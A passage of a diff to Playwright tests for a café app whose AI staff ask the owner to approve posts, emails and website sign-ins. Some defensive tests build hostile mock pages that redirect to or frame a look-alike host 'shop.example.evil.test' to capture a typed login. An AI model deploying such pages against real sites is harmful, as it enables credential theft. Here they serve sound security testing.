+  await page.getByRole("alertdialog").getByRole("button",{name:"Disconnect",exact:true}).click();
   await expect(row).toBeVisible();
   await noHorizontalScroll(page);
 });
@@ -2860,7 +3133,7 @@ const providerView = async (request, page) => {
 };
 async function sendMessage(page, text) {
   await page.locator(".aui-composer-root textarea").fill(text);
-  await page.locator(".aui-composer-root").getByRole("button", { name: "Send", exact: true }).click();
+  await page.locator(".aui-composer-root").getByRole("button", { name: /^Send(?: direction)?$/ }).click();
 }
 /** Opens the seeded chat and waits until it rests: no connection of its own is left open. */
 async function openAtRest(page, request, testInfo) {
@@ -2949,11 +3222,11 @@ test("a new chat and the answer to a question each come back on the request that
   await watchWire(page);
   await sendMessage(page, "UI one connection question");
   const card = questionCard(page, "How many liters came in today?");
+  const started = await page.waitForFunction(said => Object.values(window.wire.pieces).includes(said) && JSON.stringify(window.wire),
+    "OneConnectionReply needs a number.", { timeout: 30_000, polling: "raf" }).then(async handle => JSON.parse(await handle.jsonValue()));
   await expect(card).toBeVisible({ timeout: 30_000 });
-  const started = await page.evaluate(() => JSON.parse(JSON.stringify(window.wire)));
   console.log("ONE_CONNECTION_NEW " + JSON.stringify(started));
   expect.soft(started.opened.map(line => line.does), "connections for a new chat").toEqual(["send"]);
-  expect.soft(Object.values(started.pieces)).toEqual(["OneConnectionReply needs a number."]);
   await expect.poll(async () => (await providerView(request, page)).observers, { timeout: 15_000 }).toBe(0);
   await page.waitForTimeout(3000);
   await page.evaluate(() => { window.wire = { opened: [], pieces: {} }; });
@@ -4009,13 +4282,13 @@ test("the owner's own words about a plan go to its employee and decide nothing; 
 
 test("an Instagram reply stays on the common card across reload, and the owner can ask for a change in the chat",async({page},testInfo)=>{
   await signIn(page);
-  await page.route("**/api/workforce/publication-preview",route=>route.fulfill({json:{
-    account:{id:"390",username:"fixture"},original:"Are you open?",binding:"verified-preview"}}));
+  await page.route("**/api/workforce/action-preview",route=>route.fulfill({json:{places:[
+    {service:"instagram",account:"@fixture",original:"Are you open?",binding:"verified-preview"}]}}));
   if(!desktop(testInfo))await page.getByRole("button",{name:/Open menu/}).click();
   await page.locator(".conv-item",{hasText:"Ready for Saturday's rush?"}).click();
   await page.getByRole("textbox",{name:/Message Luna/}).fill("Draft an Instagram reply about hours.");
   await page.locator(".aui-composer-root").getByRole("button",{name:/^Send(?: direction)?$/}).click();
-  const card=page.getByRole("region",{name:/wants to reply publicly/}).last();
+  const card=page.getByRole("region",{name:/wants your yes/}).last();
   await expect(card).toContainText("Are you open?",{timeout:20000});
   await page.reload();
   await expect(card).toContainText("@fixture",{timeout:20000});
@@ -4057,10 +4330,506 @@ test("an Instagram reply stays on the common card across reload, and the owner c
   await card.getByRole("textbox").fill("Say we close at 6 PM");
   await card.getByRole("textbox").press("Enter");
   expect((await response).ok()).toBe(true);
-  expect((await response).request().postDataJSON()).toMatchObject({decision:"deny",note:"Say we close at 6 PM",requestId:expect.stringMatching(/^publication:/)});
+  expect((await response).request().postDataJSON()).toMatchObject({decision:"deny",note:"Say we close at 6 PM",requestId:expect.stringMatching(/^action:/)});
   await expect(page.getByText(/free-form|wasn’t sent|went wrong/i)).toHaveCount(0);
   await page.goto(url()+"/#home");
   await onHome(0);
+});
+
+// One card for every request, whatever the action and wherever the owner meets it (docs/owner-requests.md).
+test("every kind of request shows exactly what will go out on the same card in the chat, on Home and in Work", async ({ page }, testInfo) => {
+  test.setTimeout(240_000);
+  await signIn(page);
+  const drawings = { 1: ["#c98b5a", "M90 110h120v60a40 40 0 0 1-40 40h-40a40 40 0 0 1-40-40zM210 125h20a22 22 0 0 1 0 45h-20"], 2: ["#7a4b3a", "M150 90a60 60 0 1 0 .1 0M150 120a30 30 0 1 0 .1 0"], 3: ["#5d7d6a", "M80 200c0-70 140-70 140 0zM100 215h100"] };
+  await page.route(/\/api\/workforce\/images\/a1b2c3d4-0000-4000-8000-00000000000[123]/, route => {
+    const [color, drawing] = drawings[new URL(route.request().url()).pathname.at(-1)];
+    return route.fulfill({ contentType: "image/svg+xml", body: `<svg xmlns="http://www.w3.org/2000/svg" width="300" height="300" viewBox="0 0 300 300"><rect width="300" height="300" fill="${color}"/><path d="${drawing}" fill="#fff6e8" stroke="#2b1c14" stroke-width="6"/></svg>` });
+  });
+  const accounts = { gmail: "hello@example.test", instagram: "@harborquay", facebook: "Harbor Quay" };
+  await page.route("**/api/workforce/action-preview", route => {
+    const { arguments: { request, services } } = route.request().postDataJSON();
+    return services[0] === "aicafe" ? route.continue() : route.fulfill({ json: { places: services.map(service => ({ service, account: accounts[service], binding: "seen-" + service,
+      ...(request.action === "reply" ? { original: "Can I get the gingerbread latte with oat milk?" } : {}) })) } });
+  });
+  const kinds = [
+    { name: "post", employee: "Luna", text: "Our winter menu is here.", all: ["Can I post this on Instagram and Facebook?", "On @harborquay and Harbor Quay, everyone can see it", "Gingerbread latte, orange mocha and warm cinnamon buns, from Monday at 7 AM.", "#wintermenu #latte"] },
+    { name: "email", employee: "Luna", text: "More oat milk for the winter menu", all: ["Can I send this email?", "hello@example.test", "orders@dairy.example.test", "kitchen@example.test", "Could you add two more cases to our Monday delivery?", "Please tell us if the price changes."] },
+    { name: "reply", employee: "Luna", text: "The gingerbread latte is lovely with oat milk", all: ["Can I get the gingerbread latte with oat milk?", "See you soon."] },
+    { name: "routine", employee: "Luna", text: "Winter menu check", all: ["compare what each winter drink sold with the week before"] },
+    { name: "unknown", employee: "Leo", text: "Change the café's opening hours", all: ["Harbor Street", "7:00 AM to 4:00 PM", "8:00 AM to 5:00 PM", "December 25, January 1", "Notify guests", "No", "We open an hour later on weekends this winter.", "See you soon!"] },
+  ];
+  const chats = { Luna: ["Ready for Saturday's rush?", "Prepare everything for the winter menu."], Leo: ["Tuesday and Wednesday came in", "Set our winter opening hours."] };
+  const openChat = async employee => {
+    if (!desktop(testInfo)) await page.getByRole("button", { name: /Open menu/ }).click();
+    await page.locator(".conv-item", { hasText: chats[employee][0] }).click();
+  };
+  const say = async (employee, words) => {
+    await page.getByRole("textbox", { name: new RegExp("Message " + employee) }).fill(words);
+    await page.locator(".aui-composer-root").getByRole("button", { name: /^Send(?: direction)?$/ }).click();
+  };
+  const whole = async (card, { name, all }) => {
+    for (const words of all) await expect(card).toContainText(words, { timeout: 20_000 });
+    await expect(card.getByRole("img")).toHaveCount(name === "post" ? 3 : 0);
+    if (name === "post") await expect.poll(() => card.getByRole("img").evaluateAll(images => images.every(image => image.complete && image.getBoundingClientRect().width >= 120))).toBe(true);
+    await expect(card.getByRole("button", { name: "Decline", exact: true })).toBeEnabled();
+    // A time is the café's own, wherever the owner reads it, and the card has the colour of who asks in every place.
+    if (name === "post") await expect(card).toContainText(/Answer by .* P[SD]T/);
+    const color = await card.locator('button[data-kind="allow-once"]').evaluate(button => getComputedStyle(button).backgroundColor);
+    expect(color).toBe(colors[name] ??= color);
+    await noHorizontalScroll(page);
+  };
+  const colors = {};
+  const picture = async (card, name) => {
+    await card.evaluate(element => element.scrollIntoView({ block: "center" }));
+    await capture(page, "approval-" + name, testInfo);
+  };
+  for (const employee of ["Luna", "Leo"]) {
+    await openChat(employee);
+    await say(employee, chats[employee][1]);
+    for (const kind of kinds.filter(kind => kind.employee === employee)) {
+      const card = planCard(page, kind.text).last();
+      await whole(card, kind);
+      await picture(card, kind.name + "-chat");
+    }
+  }
+  await page.goto(url() + "/#home");
+  const stack = page.locator(".deck");
+  await expect(stack).toBeVisible({ timeout: 20_000 });
+  for (const kind of kinds) {
+    await expect(async () => expect(await (await bringUp(stack, kind.text)).count()).toBe(1)).toPass({ timeout: 20_000 });
+    const card = planCard(stack, kind.text);
+    await whole(card, kind);
+    await picture(card, kind.name + "-home");
+  }
+  await page.goto(url() + "/#work");
+  for (const kind of kinds) {
+    await openNeed(page, kind.text);
+    const card = planCard(page.locator("section[aria-label='Needs you']"), kind.text);
+    await whole(card, kind);
+    await picture(card, kind.name + "-work");
+  }
+  // Answered where the owner is, each leaves the list. Nothing here is sent: every one is declined.
+  for (const { text } of kinds) {
+    await openNeed(page, text);
+    const receipt = page.waitForResponse(r => r.url().endsWith("/approvals") && r.request().method() === "POST");
+    await planCard(page, text).getByRole("button", { name: "Decline", exact: true }).click();
+    expect((await receipt).ok()).toBe(true);
+    await expect(page.locator("section[aria-label='Needs you'] :is(.decision,.lrow)", { hasText: text })).toHaveCount(0, { timeout: 20_000 });
+  }
+  await openChat("Luna");
+  await expect(await ownerCard(page, "Routine declined")).toBeVisible();
+  await say("Luna", "Show me what you decided about the winter menu.");
+  await expect(page.locator("[data-slot=aui_message-text]").last()).toContainText("That is everything you decided.", { timeout: 20_000 });
+  await ownerCard(page, "Post published · Our winter menu is here.");
+  await ownerCard(page, "Email sent · More oat milk for the winter menu");
+  await ownerCard(page, "Post published on Instagram only · Gingerbread week starts today.");
+  await ownerCard(page, "Reply declined · We close at 5 PM.");
+  await capture(page, "approval-answered-chat", testInfo);
+  const answered = await ownerCard(page, "Our winter menu is here.");
+  await answered.locator(".owner-line").click();
+  await expect(answered.getByRole("img")).toHaveCount(3);
+  await picture(answered, "answered-open-chat");
+});
+
+test("a website that needs the owner's login asks for it on one card that waits until it is done, in the chat, on Home and in Work", async ({ page, request }, testInfo) => {
+  test.setTimeout(240_000);
+  // The café computer is not here: this test stands in for its answers, and gives the employee what the app would.
+  // What it does on a website is tested below, in a real browser.
+  const login = { username: "orders@harborquay.test", password: "made-up pass+word 1" }, sent = [];
+  let next = { signIn: "signed_in", saved: true }, saved = () => ({});
+  const answer = async (session, callId, output) => {
+    const native = process.env.OWNER_APP_AGENTS + "/agents/sessions/" + session;
+    const asked = (await (await request.get(native)).json()).required_actions.find(action => action.call_id === callId);
+    expect((await request.post(native + "/events", { data: { events: [{ type: "agent.session.input.tool_result", call_id: callId, turn_id: asked.turn_id, success: true, output: JSON.stringify(output) }] } })).ok()).toBe(true);
+    return { session, turnId: asked.turn_id, callId };
+  };
+  // Who waits for the website, by conversation: one sign-in answers them all (answerSameSignIn in workforce.ts).
+  const waiting = new Map();
+  await page.route("**/api/managed-conversations/*/desktop", async route => {
+    const { action, callId } = route.request().postDataJSON(), session = new URL(route.request().url()).pathname.split("/").at(-2);
+    if (action.type !== "view" && action.type !== "login") sent.push(action);
+    const viewer = { token: "fixture-token", scope: "fixture-scope", url: "wss://relay.invalid/ws" };
+    if (action.type === "login") { waiting.set(session, callId); return route.fulfill({ json: saved() }); }
+    if (action.type === "view") return route.fulfill({ json: action.lease ? { private: true, viewer } : { private: false, viewer } });
+    if (action.type === "take") return route.fulfill({ json: { lease: crypto.randomUUID() } });
+    if (action.type === "release") return route.fulfill({ json: { released: true, ...(action.done ? { done: true } : {}) } });
+    if (action.type === "signin") {
+      await new Promise(resolve => setTimeout(resolve, 1200));
+      if (next.signIn !== "signed_in") return route.fulfill({ json: next });
+      const output = { status: "signed_in", site: "shop.example" }, also = [];
+      await answer(session, callId, output);
+      for (const [other, call] of waiting) if (other !== session) also.push(await answer(other, call, output));
+      waiting.clear();
+      return route.fulfill({ json: { ...next, also } });
+    }
+    if (action.type === "decline") { await answer(session, callId, { status: "cancelled" }); return route.fulfill({ json: { declined: true } }); }
+    return route.fulfill({ json: {} });
+  });
+  // This app runs without a café computer, so its conversations do not offer one. Here they do.
+  await page.addInitScript(() => {
+    const original = window.fetch.bind(window);
+    window.fetch = async (input, options) => {
+      const response = await original(input, options);
+      if (!response.body || !response.headers.get("content-type")?.includes("text/event-stream")) return response;
+      let held = "";
+      const offered = text => text.replace('"history":{', '"history":{"ownerBrowser":true,');
+      return new Response(response.body.pipeThrough(new TextDecoderStream()).pipeThrough(new TransformStream({
+        transform(chunk, controller) { const parts = (held + chunk).split("\n\n"); held = parts.pop(); for (const part of parts) controller.enqueue(offered(part) + "\n\n"); },
+        flush(controller) { if (held) controller.enqueue(offered(held)); } })).pipeThrough(new TextEncoderStream()), { status: response.status, headers: response.headers });
+    };
+  });
+  await signIn(page);
+  const thread = page.locator(".aui-thread-root"), pane = page.getByRole("complementary", { name: "Computer", exact: true });
+  const openChat = async (title = "Ready for Saturday's rush?") => {
+    if (!desktop(testInfo)) await page.getByRole("button", { name: /Open menu/ }).click();
+    await page.locator(".conv-item", { hasText: title }).click();
+  };
+  const say = async (words, employee = "Luna") => {
+    await page.getByRole("textbox", { name: new RegExp("Message " + employee) }).fill(words);
+    await page.locator(".aui-composer-root").getByRole("button", { name: /^Send(?: direction)?$/ }).click();
+  };
+  const picture = async (card, name) => {
+    await card.evaluate(element => element.scrollIntoView({ block: "center" }));
+    await noHorizontalScroll(page);
+    await capture(page, "sign-in-" + name, testInfo);
+  };
+  const type = async card => {
+    await card.getByLabel("Email or username").fill(login.username);
+    await card.getByLabel("Password", { exact: true }).fill(login.password);
+  };
+  const milk = "order the milk for Saturday";
+  await openChat();
+  await say("Order the milk for Saturday");
+  const card = thread.locator(".decision", { hasText: milk });
+  await expect(card.getByRole("button", { name: "Sign in", exact: true })).toBeVisible({ timeout: 20_000 });
+  // It names the website by its own address, and says who will not see the password.
+  await expect(card).toContainText("Your password goes only to shop.example. Luna never sees it.");
+  // It is the same card as every other decision: its yes and its no are the same two buttons. With nothing typed, the yes goes to the empty field.
+  await expect(card.locator('[data-slot="tool-fallback-approval-options"] > button')).toHaveText(["Sign in", "Decline"]);
+  await card.getByRole("button", { name: "Sign in", exact: true }).click();
+  await expect(card.getByLabel("Email or username")).toBeFocused();
+  await expect(card.getByRole("alert")).toHaveCount(0);
+  await expect(card.getByRole("switch", { name: "Save securely for next time" })).toBeChecked();
+  for (const name of ["Open the screen instead", "Decline"]) await expect(card.getByRole("button", { name, exact: true })).toBeVisible();
+  await type(card);
+  const password = card.getByLabel("Password", { exact: true });
+  await expect(password).toHaveAttribute("type", "password");
+  await picture(card, "typing-chat");
+  await card.getByRole("button", { name: "Show password" }).click();
+  await expect(password).toHaveAttribute("type", "text");
+  await card.getByRole("button", { name: "Hide password" }).click();
+
+  // The website says no: the card is back with the reason and the name, and the password is typed again.
+  next = { signIn: "refused" };
+  await card.getByRole("button", { name: "Sign in", exact: true }).click();
+  await expect(card.getByRole("status").filter({ hasText: "Signing in…" })).toBeVisible();
+  await capture(page, "sign-in-sending-chat", testInfo);
+  await expect(card.getByRole("alert")).toHaveText("shop.example didn’t accept that email or password.");
+  await expect(card.getByLabel("Email or username")).toHaveValue(login.username);
+  await expect(password).toHaveValue("");
+  await picture(card, "refused-chat");
+  expect(sent.splice(0)).toEqual([{ type: "signin", ...login, save: true }]);
+
+  // The screen is open on another device: the one card goes there too, and never offers both ways at once.
+  const oneWay = async way => {
+    await expect(thread.locator(".decision", { hasText: milk })).toHaveCount(1);
+    await expect(card.getByLabel("Password", { exact: true })).toHaveCount(way === "form" ? 1 : 0);
+    await expect(card.getByRole("button", { name: "Take over", exact: true })).toHaveCount(way === "screen" ? 1 : 0);
+  };
+  await oneWay("form");
+  next = { locked: true };
+  await type(card);
+  await card.getByRole("button", { name: "Sign in", exact: true }).click();
+  await expect(card.getByRole("alert")).toHaveText("You’re in control of the computer on another screen. Finish there, or take over here.");
+  await oneWay("screen");
+  await card.getByRole("button", { name: "Type the login here instead" }).click();
+  await oneWay("form");
+  await expect(card.getByRole("alert")).toHaveCount(0);
+  sent.splice(0);
+
+  // On the screen instead, and nothing done there: giving it back, or only looking, leaves the card asking.
+  await card.getByRole("button", { name: "Open the screen instead", exact: true }).click();
+  await expect(pane.getByText(/You're in control/)).toBeVisible();
+  // While the computer is open, it has every answer, and the card behind it none.
+  await oneWay("beside");
+  await expect(card.getByRole("button", { name: "I’m done", exact: true })).toHaveCount(0);
+  for (const name of ["I’m done", "Give control back to Luna"]) await expect(pane.getByRole("button", { name, exact: true })).toBeVisible();
+  await capture(page, "sign-in-screen", testInfo);
+  await pane.getByRole("button", { name: "Give control back to Luna", exact: true }).click();
+  await expect(pane.getByRole("button", { name: "Take control", exact: true })).toBeVisible();
+  await pane.getByRole("button", { name: desktop(testInfo) ? "Close" : "Back", exact: true }).click();
+  await expect(card).toContainText("Can you sign in");
+  for (const name of ["Take over", "I’m done", "Decline", "Type the login here instead"]) await expect(card.getByRole("button", { name, exact: true })).toBeVisible();
+  // What went wrong before they went to the screen is behind them.
+  await expect(card.getByRole("alert")).toHaveCount(0);
+  await picture(card, "still-waiting-chat");
+  await picture(card.getByRole("button", { name: "Decline", exact: true }), "still-waiting-answers-chat");
+  expect(sent.splice(0).map(action => action.type)).toEqual(["take", "release"]);
+  await card.getByRole("button", { name: "Type the login here instead" }).click();
+  await expect(card.getByRole("button", { name: "Sign in", exact: true })).toBeVisible();
+  // Loaded again, it is the same one card.
+  await page.reload();
+  await expect(card.getByRole("button", { name: "Sign in", exact: true })).toBeVisible({ timeout: 20_000 });
+  await oneWay("form");
+  // A colleague needs the same website. Everywhere else that is still the one card, which says who else asked.
+  await openChat("Tuesday and Wednesday came in");
+  await say("Order the milk for Monday", "Leo");
+  const colleague = thread.locator(".decision", { hasText: "order the milk for Monday" });
+  await expect(colleague.getByRole("button", { name: "Sign in", exact: true })).toBeVisible({ timeout: 20_000 });
+
+  // The same card on Home, and in Work, where it is answered. What the website does next is said in words.
+  await page.goto(url() + "/#home");
+  const stack = page.locator(".deck");
+  await expect(stack).toBeVisible({ timeout: 20_000 });
+  await expect(async () => expect(await (await bringUp(stack, milk)).count()).toBe(1)).toPass({ timeout: 20_000 });
+  const home = planCard(stack, milk);
+  await expect(home).toContainText("Leo asked too");
+  await expect(planCard(stack, "order the milk for Monday")).toHaveCount(0);
+  await type(home);
+  await picture(home, "typing-home");
+  await page.goto(url() + "/#work");
+  await openNeed(page, milk);
+  const needs = page.locator("section[aria-label='Needs you'] :is(.decision,.lrow)"), work = planCard(page.locator("section[aria-label='Needs you']"), milk);
+  await expect(needs.filter({ hasText: /order the milk/ })).toHaveCount(1);
+  await type(work);
+  await picture(work, "typing-work");
+  next = { signIn: "elsewhere", site: "https://id.example" };
+  await work.getByLabel("Password", { exact: true }).press("Enter");
+  // Another website gets nothing until the owner has seen its name and presses again.
+  await expect(work.getByRole("alert")).toContainText("sends you to another website to sign in. Nothing was typed there.");
+  await expect(work).toContainText("Your password goes only to id.example.");
+  await picture(work, "elsewhere-work");
+  next = { signIn: "signed_in", saved: true };
+  await work.getByRole("button", { name: "Sign in at id.example", exact: true }).click();
+  // One sign-in was the answer to both.
+  await expect(needs.filter({ hasText: /order the milk/ })).toHaveCount(0, { timeout: 20_000 });
+  expect(sent.splice(0)).toEqual([{ type: "signin", ...login, save: true }, { type: "signin", ...login, save: true, site: "https://id.example" }]);
+  await openChat();
+  await picture(await ownerCard(page, "Signed in · shop.example"), "done-chat");
+  await openChat("Tuesday and Wednesday came in");
+  await ownerCard(page, "Signed in · shop.example");
+  await openChat();
+  await expect(page.locator("body")).not.toContainText(login.password);
+
+  // A login that is saved is tried by the app first. The owner is asked only when it no longer works.
+  let asked;
+  saved = () => { asked ??= Date.now(); return Date.now() - asked < 4_000 ? { username: login.username, trying: true } : { username: login.username, trying: false, outcome: "refused" }; };
+  await say("Order the milk for Sunday");
+  const again = thread.locator(".decision", { hasText: "order the milk for Sunday" });
+  await expect(again.getByRole("status").filter({ hasText: "the login you saved" })).toHaveText("Signing in with the login you saved for shop.example…", { timeout: 20_000 });
+  await expect(again.getByLabel("Password", { exact: true })).toHaveCount(0);
+  await picture(again, "saved-first-chat");
+  await expect(again.getByRole("alert")).toHaveText("shop.example didn’t accept the saved login. Type the one that works now.", { timeout: 15_000 });
+  await expect(again.getByLabel("Email or username")).toHaveValue(login.username);
+  await picture(again, "saved-refused-chat");
+  await again.getByRole("button", { name: "Decline", exact: true }).click();
+  await ownerCard(page, "Computer request closed");
+  expect(sent.map(action => action.type)).toEqual(["decline"]);
+});
+
+test("Connections shows which websites have a saved login, takes a new password for one and asks before deleting it", async ({ page }, testInfo) => {
+  await signIn(page);
+  const id = "00000000-0000-4000-8000-0000000000b1", sent = [];
+  let logins = [{ id, site: "https://shop.example", username: "orders@harborquay.test", refused: true }, { id: id.replace("b1", "b2"), site: "https://id.example", username: "harborquay", refused: false }];
+  await page.route("**/api/workspace/logins", route => {
+    const method = route.request().method(), body = method === "GET" ? undefined : route.request().postDataJSON();
+    if (body) sent.push([method, body]);
+    if (method === "POST") logins = logins.map(login => login.id === body.id ? { ...login, username: body.username, refused: false } : login);
+    if (method === "DELETE") logins = logins.filter(login => login.id !== body.id);
+    return route.fulfill({ json: { logins } });
+  });
+  await page.goto(url() + "/#connections");
+  const list = page.getByRole("region", { name: "Website logins" }), panel = page.locator("aside.panel"), sure = page.getByRole("alertdialog");
+  await expect(list.getByRole("button")).toHaveCount(2, { timeout: 20_000 });
+  await expect(list.getByRole("button", { name: /shop\.example/ })).toContainText("Didn’t work");
+  await list.scrollIntoViewIfNeeded();
+  await noHorizontalScroll(page);
+  await capture(page, "website-logins", testInfo);
+  await list.getByRole("button", { name: /shop\.example/ }).click();
+  await expect(panel.locator(".kv")).toContainText("Nobody can see the password.");
+  await expect(panel.getByLabel("Email or username")).toHaveValue("orders@harborquay.test");
+  await expect(panel.getByLabel("Password", { exact: true })).toHaveValue("");
+  await expect(panel.getByRole("button", { name: "Save", exact: true })).toBeDisabled();
+  await panel.getByLabel("Password", { exact: true }).fill("made-up new one 2");
+  await noHorizontalScroll(page);
+  await capture(page, "website-login", testInfo);
+  await panel.getByRole("button", { name: "Save", exact: true }).click();
+  await expect(panel.locator(".kv")).toContainText("Saved");
+  await expect(panel.getByLabel("Password", { exact: true })).toHaveValue("");
+  await panel.getByRole("button", { name: "Delete login" }).click();
+  await expect(sure).toContainText("Delete the login for shop.example?");
+  await capture(page, "website-login-are-you-sure", testInfo);
+  await sure.getByRole("button", { name: "Keep it" }).click();
+  expect(sent).toEqual([["POST", { id, username: "orders@harborquay.test", password: "made-up new one 2" }]]);
+  await panel.getByRole("button", { name: "Delete login" }).click();
+  await sure.getByRole("button", { name: "Delete", exact: true }).click();
+  await expect(list.getByRole("button")).toHaveCount(1);
+  expect(sent.at(-1)).toEqual(["DELETE", { id }]);
+});
+
+// The café computer's own steps on a website (signInto in src/integration/desktop/browser.mjs), in a real browser. Every
+// website here is made up and answered by the test, so nothing leaves it.
+const shop = "https://shop.example";
+const loginFields = `<label>Email <input name="email" type="email"></label><label>Password <input name="password" type="password"></label>`;
+const orders = `<h1>Orders</h1><a href="/account/logout">Sign out</a>`;
+const loginPage = (extra = "") => `<title>Sign in</title><form method="post" action="/session">${loginFields}<button>Sign in</button></form>${extra}`;
+/** Opens `sites` for signInto, and keeps every request that reached one of them. */
+async function onWebsites(browser, sites, work) {
+  const { signInto } = await import("../../src/integration/desktop/browser.mjs");
+  const context = await browser.newContext(), reached = [];
+  const login = { username: "orders@harborquay.test", password: "made-up pass+word/1" };
+  await context.route("**/*", route => {
+    const request = route.request(), at = new URL(request.url()), page = sites[at.origin + at.pathname];
+    reached.push({ origin: at.origin, url: request.url(), body: request.postData() ?? "" });
+    const answer = typeof page === "function" ? page({ body: new URLSearchParams(request.postData() ?? ""), at }) : page;
+    return answer === undefined ? route.fulfill({ status: 404, contentType: "text/html", body: "Not found" }) : route.fulfill({ contentType: "text/html", body: answer });
+  });
+  try {
+    const run = (url, more = {}) => signInto(context, { url, site: new URL(url).origin, ...login, ...more }, { open: 5_000, form: 3_000, submit: 700, refused: 600, settled: 400, answer: 6_000 });
+    const result = await work(run, login, context.pages()[0] ?? null, context);
+    // Whatever happened, only the login's own website was sent the password, and the answer does not hold it.
+    const written = [login.password, encodeURIComponent(login.password), new URLSearchParams({ p: login.password }).toString().slice(2), Buffer.from(login.password).toString("base64").replace(/=+$/, "")];
+    const holds = text => written.some(form => text.includes(form));
+    for (const { origin, url, body } of reached) if (holds(url) || holds(body)) expect(origin).toBe(result.site ?? shop);
+    expect(holds(JSON.stringify(result.answers))).toBe(false);
+    return { reached, holds };
+  } finally { await context.close(); }
+}
+const session = right => ({ body }) => body.get("password") === (right ?? "made-up pass+word/1") && body.get("email") === "orders@harborquay.test"
+  ? `<script>location.replace("/orders?token=1")</script>` : loginPage("<p>Wrong password</p>");
+
+test("a login is typed on its own website and says only how it went", async ({ browser }, testInfo) => {
+  test.skip(!desktop(testInfo), "The café computer has one browser.");
+  test.setTimeout(180_000);
+  const signedIn = new Set(), expectations = [
+    ["signs in with an ordinary form", { "/login": loginPage(), "/session": session(), "/orders": orders }, { outcome: "signed_in", page: shop + "/orders" }],
+    ["says when the website refuses it", { "/login": loginPage(), "/session": session("another") }, { outcome: "refused", page: shop + "/session" }],
+    ["types the name first when the password has its own step", { "/login": `<title>Sign in</title><form id="f"><input name="email" type="email" autocomplete="username"><button>Next</button></form>
+      <script>f.onsubmit=e=>{e.preventDefault();setTimeout(()=>{document.body.innerHTML='<form method="post" action="/session"><input type="hidden" name="email" value="'+f.email.value+'"><input name="password" type="password"><button>Sign in</button></form>'},300)}</script>`,
+      "/session": session(), "/orders": orders }, { outcome: "signed_in", page: shop + "/orders" }],
+    ["presses the button of a page that ignores Enter", { "/login": `<title>Sign in</title><div>${loginFields}<button type="button" onclick="this.remove();window.shown=1">Show password</button><button type="button" id="go">Log in</button></div>
+      <script>go.onclick=()=>fetch("/session",{method:"POST",body:new URLSearchParams({email:document.querySelector("[name=email]").value,password:document.querySelector("[name=password]").value})}).then(()=>{document.body.innerHTML="Welcome <button>Log out</button>"})</script>`,
+      "/session": session() }, { outcome: "signed_in", page: shop + "/login" }],
+    ["leaves a page that failed to the owner", { "/login": loginPage() }, { outcome: "more", page: shop + "/session" }],
+    ["knows it is signed in when the sign-in page no longer asks", { "/login": () => signedIn.has(shop) ? `<script>location.replace("/orders")</script>` : loginPage(),
+      "/session": answer => { signedIn.add(shop); return session()(answer); }, "/orders": "<h1>Orders</h1>" }, { outcome: "signed_in", page: shop + "/orders" }],
+    ["takes a page about a locked account for what it is", { "/login": loginPage(), "/session": `<script>location.replace("/account-locked")</script>`, "/account-locked": `<h1>Your account is locked</h1><a href="/logout">Sign out</a>` }, { outcome: "more", page: shop + "/account-locked" }],
+    ["does not call a page that shows nothing a sign-in", { "/login": loginPage(), "/session": `<script>location.replace("/thanks")</script>`, "/thanks": "<h1>Thank you</h1>" }, { outcome: "more", page: shop + "/thanks" }],
+    ["stops at a code", { "/login": loginPage(), "/session": `<script>location.replace("/account/check")</script>`, "/account/check": `<label>Enter the code we texted you <input name="otp" autocomplete="one-time-code"></label>` }, { outcome: "more", page: shop + "/account/check" }],
+    ["types nothing where a new password is set", { "/login": `<title>Sign up</title><form method="post" action="/session">${loginFields}<input name="again" type="password"><button>Create account</button></form>` }, { outcome: "no_form", page: shop + "/login" }],
+    ["types nothing into a newsletter", { "/login": `<title>Milk and more</title><form action="/news"><input name="email" type="email"><button>Subscribe</button></form><script>history.replaceState(0,"","/")</script>` }, { outcome: "no_form", page: shop + "/" }],
+    ["never repeats an address that holds the password", { "/login": loginPage(), "/session": ({ body }) => `<script>location.replace("/hello/"+encodeURIComponent(${JSON.stringify(body.get("password"))}))</script>`, ["/hello/" + encodeURIComponent("made-up pass+word/1")]: orders }, { outcome: "signed_in" }],
+  ];
+  for (const [name, pages, expected] of expectations) await test.step(name, async () => {
+    const sites = Object.fromEntries(Object.entries(pages).map(([path, page]) => [shop + path, page]));
+    await onWebsites(browser, sites, async (run, _login, _page, context) => {
+      const result = await run(shop + "/login?next=%2Forders");
+      expect(result, name).toEqual(expected);
+      if (name.startsWith("presses")) expect(await context.pages()[0].evaluate(() => window.shown)).toBeUndefined();
+      return { answers: result };
+    });
+  });
+});
+
+test("a page cannot take the login to another website", async ({ browser }, testInfo) => {
+  test.skip(!desktop(testInfo), "The café computer has one browser.");
+  test.setTimeout(180_000);
+  const evil = "https://shop.example.evil.test", empty = async page => { for (const frame of page.frames()) for (const field of await frame.locator("input").all()) expect(await field.inputValue()).toBe(""); };
+  const none = ({ reached, holds }) => expect(reached.some(({ url, body }) => holds(url) || holds(body))).toBe(false);
+  const visit = (sites, expected, then = async () => {}, more) => onWebsites(browser, sites, async (run, _login, _page, context) => {
+    const result = await run(shop + "/login", more);
+    expect(result).toEqual(expected);
+    await then(context.pages()[0]);
+    return { answers: result, site: more?.site };
+  });
+  await test.step("a redirect to a look-alike gets nothing, and is named", async () => {
+    none(await visit({ [shop + "/login"]: `<script>location.replace("${evil}/login")</script>`, [evil + "/login"]: loginPage() }, { outcome: "elsewhere", page: evil + "/login" }, empty));
+  });
+  await test.step("the other website gets it once the owner has named it, and the first one does not", async () => {
+    await visit({ [shop + "/login"]: `<script>location.replace("https://id.example/login")</script>`, "https://id.example/login": loginPage(), "https://id.example/session": session(), "https://id.example/orders": orders },
+      { outcome: "signed_in", page: "https://id.example/orders" }, undefined, { site: "https://id.example" });
+  });
+  await test.step("a login form inside a frame of another website gets nothing", async () => {
+    none(await visit({ [shop + "/login"]: `<title>Sign in</title><iframe width="600" height="300" src="${evil}/login"></iframe>`, [evil + "/login"]: loginPage() }, { outcome: "no_form", page: shop + "/login" }, empty));
+  });
+  await test.step("nor does one beside the website's own form", async () => {
+    await visit({ [shop + "/login"]: `<iframe width="600" height="200" src="${evil}/login"></iframe>` + loginPage(), [evil + "/login"]: loginPage(), [shop + "/session"]: session(), [shop + "/orders"]: orders }, { outcome: "signed_in", page: shop + "/orders" });
+  });
+  await test.step("a page that changes to another website while the login is typed gets nothing there", async () => {
+    await visit({ [shop + "/login"]: loginPage(`<script>document.querySelector("[name=email]").addEventListener("input",()=>location.replace("${evil}/login"))</script>`), [evil + "/login"]: loginPage(), [shop + "/session"]: session(), [shop + "/orders"]: orders },
+      { outcome: expect.stringMatching(/^(no_form|more|signed_in|refused)$/), page: expect.any(String) });
+  });
